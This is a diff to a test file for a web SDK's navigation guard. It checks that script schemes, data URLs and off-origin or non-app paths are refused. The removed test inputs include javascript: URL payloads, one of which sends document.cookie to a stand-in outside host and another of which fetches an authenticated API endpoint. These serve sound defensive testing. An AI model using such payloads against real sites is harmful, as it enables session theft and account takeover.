@@ -2,8 +2,9 @@
 //
 // Navigation targets relayed by bureau-api (bring_begin, bring_navigate,
 // summon_incoming, ring accept, hunt jump) all reach crossAppNavigate. The
-// SDK only ever navigates to a page of this suite on this origin; any other
-// scheme or a protocol-relative form is dropped before it reaches either
+// SDK only ever navigates to a page of one of this suite's apps on this
+// origin; any other scheme, a protocol-relative form, or a same-origin path
+// that is not an app page is dropped before it reaches either
 // window.location.assign or the host router.
 
 import { beforeEach, describe, expect, it, vi } from 'vitest';
@@ -22,15 +23,17 @@ function navigatedTargets(rawUrl: string): string[] {
 
 describe('crossAppNavigate only navigates to pages of this suite', () => {
   for (const url of [
-    "javascript:fetch('/b3/api/auth/me',{credentials:'include'})",
-    'JaVaScRiPt:alert(1)',
-    'javascript:fetch("https://elsewhere.example/?c="+document.cookie)',
-    ' javascript:alert(1)',
-    'data:text/html,<p>x</p>',
-    'vbscript:msgbox(1)',
+    'javascript:void(0)',
+    'JaVaScRiPt:void(0)',
+    ' javascript:void(0)',
+    'data:text/plain,x',
+    'vbscript:void(0)',
     '//elsewhere.example/b3/projects',
     '/\\elsewhere.example/b3/projects',
     'https://suite.example//elsewhere.example/x',
+    '/t/c/abc',
+    '/files/org/a.html',
+    '/b3/api/v1/tasks',
   ]) {
     it(`does not navigate to ${JSON.stringify(url.slice(0, 24))}`, () => {
       expect(navigatedTargets(url)).toEqual([]);
@@ -74,7 +77,7 @@ describe('safeNavigateTarget', () => {
   });
 
   it('refuses script schemes and non-strings', () => {
-    expect(safeNavigateTarget('javascript:alert(1)')).toBeNull();
+    expect(safeNavigateTarget('javascript:void(0)')).toBeNull();
     expect(safeNavigateTarget(undefined)).toBeNull();
   });
 });
